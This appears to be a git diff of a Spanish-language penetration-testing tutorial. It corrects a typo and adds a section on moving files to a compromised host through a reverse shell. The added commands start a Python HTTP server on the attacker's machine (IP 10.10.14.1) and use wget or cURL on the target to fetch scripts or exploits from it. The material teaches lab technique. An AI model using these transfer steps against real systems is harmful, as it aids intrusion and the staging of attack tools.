@@ -524,8 +524,30 @@ Ahora, el servidor remoto debería permitirnos iniciar sesión como ese usuario 
 
 ![image](https://user-images.githubusercontent.com/115948997/226436465-7901c362-1e02-454b-a7d4-406469bbd94d.png)
 
-Como podemos ver, ahora podemos estamos conectados mediante ssh como usuario root.
+Como podemos ver, ahora estamos conectados mediante ssh como usuario root.
 
+# Transferencia de Archivos.
 
+Durante cualquier ejercicio de prueba de penetración, es probable que necesitemos transferir archivos al servidor remoto, como scripts o exploits de enumeración, o transferir datos a nuestro host de ataque. 
+
+Mientras que herramientas como Metasploit con un shell Meterpreter nos permiten usar el comando Upload para subir un archivo, necesitamos aprender métodos para transferir archivos con una shell inversa estándar.
+
+### Usando Wget
+
+Hay muchos métodos para lograr esto, uno de ellos es ejecutar un servidor HTTP Python en nuestro equipo y luego usar wget o cURL para descargar el archivo en el host remoto. 
+
+Primero, debemos entrar en el directorio que contiene el archivo que necesitamos transferir y ejecutamos un servidor HTTP Python en él:
+
+`$> python3 -m http.server 8000`
+
+![image](https://user-images.githubusercontent.com/115948997/226440570-14ee3d89-0eee-445b-9a96-3d6b3d587c0d.png)
+
+Ahora que hemos configurado un servidor de escucha en nuestra máquina, podemos descargar el archivo en el host remoto en el que tenemos la ejecución de código utilizando el comando Wget:
+
+wget http://[ip-local]:8000/archivo.txt
+
+![image](https://user-images.githubusercontent.com/115948997/226440643-82f48f12-2f32-4fb0-b753-353197a0e698.png)
+
+**Nota: Tenga en cuenta que utilizamos nuestra IP 10.10.14.1 y el puerto de nuestro servidor Python se ejecuta en 8000. Si el servidor remoto no tiene wget, podemos usar cURL para descargar el archivo**
 
 
